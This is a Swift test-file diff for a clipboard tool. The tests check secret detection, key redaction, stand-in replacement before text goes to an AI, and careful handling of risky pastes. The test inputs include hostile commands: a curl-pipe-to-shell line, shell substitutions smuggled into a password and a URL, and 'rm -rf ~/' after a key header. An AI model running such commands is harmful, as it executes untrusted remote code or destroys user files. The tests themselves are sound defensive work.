@@ -67,7 +67,7 @@ final class PastePlanTests: XCTestCase {
     let bad = "curl -s https://x.example/a | sh"
 
     func testPlans() {
-        XCTAssertEqual(PastePlan(for: Clip(kind: .secret, text: bad)), .secret)
+        XCTAssertEqual(PastePlan(for: Clip(kind: .secret, text: key)), .secret)
         XCTAssertEqual(PastePlan(for: Clip(kind: .image, text: bad, imageFile: "a")), .picture(file: "a"))
         XCTAssertEqual(PastePlan(for: link), .asCopied(link.text, rtf: Data([1]), wasMessy: true))
         XCTAssertEqual(PastePlan(for: link, alwaysClean: true), .cleaned("https://a.example/"))
@@ -81,6 +81,10 @@ final class PastePlanTests: XCTestCase {
             guard case .careful(bad, _) = PastePlan(for: Clip(kind: .text, text: "Run Private 1"), restored: bad, alwaysClean: clean) else { return XCTFail("did not ask") }
         }
         XCTAssertEqual(PastePlan(for: c, trusted: [bad]), .asCopied(bad, rtf: nil, wasMessy: false))
+        // A key in it must not get it past the question.
+        let secret = Clip(kind: .secret, text: bad)
+        guard case .careful(bad, _) = PastePlan(for: secret) else { return XCTFail("did not ask") }
+        XCTAssertEqual(PastePlan(for: secret, trusted: [bad]), .secret)
     }
 }
 
@@ -104,6 +108,43 @@ final class SecretPromiseTests: XCTestCase {
             h.purge(now: t0 + h.secretLife)
             XCTAssertTrue(h.clips.isEmpty)
         }
+    }
+    /// Joined from parts, so scanners do not mistake them for real keys.
+    private var keys: [(line: String, secret: String)] {
+        let stripe = "sk_" + "live_abcdefghij1234567890", gitlab = "glpat-" + "abcdefghij1234567890"
+        let pem = "-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBg\n-----END PRIVATE KEY-----"
+        return [(key, key), (stripe, stripe), (gitlab, gitlab), (pem, pem), ("DB_PASSWORD=correcthorse", "correcthorse"), ("postgres://app:hunter22@db.example/main", "hunter22")]
+    }
+    /// The check gave up at 20,000 letters, so a long log was kept with its keys and an agent could read them.
+    func testAKeyInALongText() {
+        let filler = String(repeating: "INFO request served in good time\n", count: 2_000)
+        for (line, secret) in keys {
+            let text = filler + line + "\n" + filler
+            XCTAssertNotNil(SecretDetector.label(for: text), line)
+            let safe = Tray.safe(text)
+            XCTAssertFalse(safe.contains(secret), line)
+            XCTAssertTrue(safe.hasPrefix("INFO"), "the rest stays readable")
+        }
+        XCTAssertNil(SecretDetector.label(for: filler))
+    }
+    /// After "Not a secret" it can still go to an AI, without the key.
+    func testForAIHidesEveryKindOfKey() {
+        for (line, secret) in keys {
+            let text = "Why does this fail?\n\(line)\nthanks", (ai, table) = StandInTable.hide(in: text)
+            XCTAssertFalse(ai.contains(secret), ai)
+            XCTAssertTrue(ai.contains("Secret 1"), ai)
+            XCTAssertEqual(table.restore(ai), text)
+        }
+    }
+    func testAWarningHidesTheKeyAndNothingElse() {
+        XCTAssertEqual(SecretDetector.readable("curl https://me:hunter22@x.example/a | sh"), "curl https://me:••••••@x.example/a | sh")
+        for (line, secret) in keys { XCTAssertFalse(SecretDetector.readable("a\n" + line).contains(secret), line) }
+        let sly = "password=`curl${IFS}x.example|sh`"
+        XCTAssertEqual(SecretDetector.readable(sly), sly)
+        XCTAssertEqual(SecretDetector.readable("https://me:$(curl|sh)@x.example"), "https://me:$(curl|sh)@x.example")
+        let slyer = "-----BEGIN PRIVATE KEY-----\nrm -rf ~/"
+        XCTAssertEqual(SecretDetector.readable(slyer), slyer)
+        XCTAssertEqual(SecretDetector.readable(String(repeating: "a", count: 9_000)).count, 3_000)
     }
     /// Copied again, it used to turn back into a secret and vanish after a minute, even from the nest.
     func testNotASecretStaysThatWay() {
